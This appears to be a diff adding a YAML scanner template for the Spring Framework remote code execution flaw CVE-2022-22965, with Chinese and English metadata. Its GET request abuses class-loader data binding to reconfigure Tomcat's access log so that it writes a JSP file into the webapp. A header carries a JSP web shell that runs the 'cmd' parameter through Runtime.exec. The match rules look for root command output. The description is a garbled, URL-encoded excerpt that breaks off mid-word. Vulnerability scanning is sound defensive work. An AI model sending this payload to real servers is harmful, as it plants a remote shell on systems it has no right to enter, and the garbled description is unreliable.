@@ -1,0 +1,95 @@
+Id:
+VulnIde: 'vuln-Tss-5361'
+Name: 'Spring Framework JDK &gt;= 9 远程代码执行漏洞（CVE-2022-22965）'
+CVEId: 'CVE-2022-22965'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/CVE_2022_22965_war/spring/get-user-info?password=password&user.name=enokiy&user.age=100&names[0]=aaaaaa&class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp&class.module.classLoader.resources.context.parent.pipeline.first.fileDateFormat=_3&class.module.classLoader.resources.context.parent.pipeline.first.checkExists=true&class.module.classLoader.resources.context.parent.pipeline.first.rotatable=true&class.module.classLoader.resources.context.parent.pipeline.first.prefix=test&class.module.classLoader.resources.context.parent.pipeline.first.buffered=false&class.module.classLoader.resources.context.parent.pipeline.first.directory=/XXXX/webapps/CVE_2022_22965_war/&class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7BCVE-Test-Poc%7Di'
+    Headers: |-
+      Accept: */*
+      CVE-Test-Poc: <% java.io.InputStream in=Runtime.getRuntime().exec(request.getParameter("cmd")).getInputStream();int a=-1;byte[] b=new byte[2048];out.print("<pre>");while(a=in.read(b)!=-1){out.println(new String(b));} out.print("</pre>"); %>
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Spring Framework JDK &gt;= 9 远程代码执行漏洞（CVE-2022-22965）
+  
+  【复现要点（语料节选）】
+  %3Ch3%3E漏洞简介%3C/h3%3E
+  %3Cp%3E最近spring爆出重磅级CVE漏洞，cve信息显示"A Spring MVC or Spring WebFlux application running on JDK 9+ may be vulnerable to remote code execution (RCE) via data binding. The specific exploit requires the application to run on Tomcat as a WAR deployment. If the application is deployed as a Spring Boot executable jar, i.e. the default, it is not vulnerable to the exploit. However, the nature of the vulnerability is more general, and there may be other ways to exploit it.(在 JDK 9+ 上运行的 Spring MVC 或 Spring WebFlux应用程序可能容易受到通过数据绑定的远程代码执行 (RCE) 的攻击。具体的利用需要应用程序作为war包部署在 Tomcat上运行。 如果应用程序部署为Spring Boot可执行jar，即默认值，则它不易受到攻击。但是，该漏洞的性质更为普遍，可能还有其他方法可以利用它)"。本次分析通过复现该CVE学习漏洞原理。%3C/p%3E
+  %3Ch3%3Ejava Bean API%3C/h3%3E
+  %3Cp%3E看springmvc的参数绑定原理之前，我们先来看下java Bean相关的一些API。%3C/p%3E
+  %3Cul%3E
+  %3Cli%3Ejava Bean:实际上是一种规范，当一个类满足这个规范，这个类就能被其它特定的类调用。一个类被当作java Bean使用时，该类包含一组私有属性，通过public的 get/is%3C!-- raw HTML omitted --%3E()或set%3C!-- raw HTML omitted --%3E(%3C!-- raw HTML omitted --%3E)方法对属性进行读写操作。%3C/li%3E
+  %3Cli%3EIntrospector（内省）: The Introspector class provides a standard way for tools to learn about the properties, events, and methods supported by a target Java Bean.%3Cbr%3E
+  For each of tho
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-9011）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109011
+  https://github.com/Enokiy/spring-RCE-CVE-2022-22965
+  https://tomcat.apache.org/tomcat-8.0-doc/config/valve.html
+  https://tomcat.apache.org/tomcat-8.0-doc/config/valve.html%3C/a%3E%3C/li%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Spring Framework JDK &gt;= 9 远程代码执行漏洞（CVE-2022-22965）
+    Description: |
+      【语料描述】Spring Framework JDK &gt;= 9 远程代码执行漏洞（CVE-2022-22965）
+      
+      【复现要点（语料节选）】
+      %3Ch3%3E漏洞简介%3C/h3%3E
+      %3Cp%3E最近spring爆出重磅级CVE漏洞，cve信息显示"A Spring MVC or Spring WebFlux application running on JDK 9+ may be vulnerable to remote code execution (RCE) via data binding. The specific exploit requires the application to run on Tomcat as a WAR deployment. If the application is deployed as a Spring Boot executable jar, i.e. the default, it is not vulnerable to the exploit. However, the nature of the vulnerability is more general, and there may be other ways to exploit it.(在 JDK 9+ 上运行的 Spring MVC 或 Spring WebFlux应用程序可能容易受到通过数据绑定的远程代码执行 (RCE) 的攻击。具体的利用需要应用程序作为war包部署在 Tomcat上运行。 如果应用程序部署为Spring Boot可执行jar，即默认值，则它不易受到攻击。但是，该漏洞的性质更为普遍，可能还有其他方法可以利用它)"。本次分析通过复现该CVE学习漏洞原理。%3C/p%3E
+      %3Ch3%3Ejava Bean API%3C/h3%3E
+      %3Cp%3E看springmvc的参数绑定原理之前，我们先来看下java Bean相关的一些API。%3C/p%3E
+      %3Cul%3E
+      %3Cli%3Ejava Bean:实际上是一种规范，当一个类满足这个规范，这个类就能被其它特定的类调用。一个类被当作java Bean使用时，该类包含一组私有属性，通过public的 get/is%3C!-- raw HTML omitted --%3E()或set%3C!-- raw HTML omitted --%3E(%3C!-- raw HTML omitted --%3E)方法对属性进行读写操作。%3C/li%3E
+      %3Cli%3EIntrospector（内省）: The Introspector class provides a standard way for tools to learn about the properties, events, and methods supported by a target Java Bean.%3Cbr%3E
+      For each of tho
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-9011）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-9011)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-9011). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
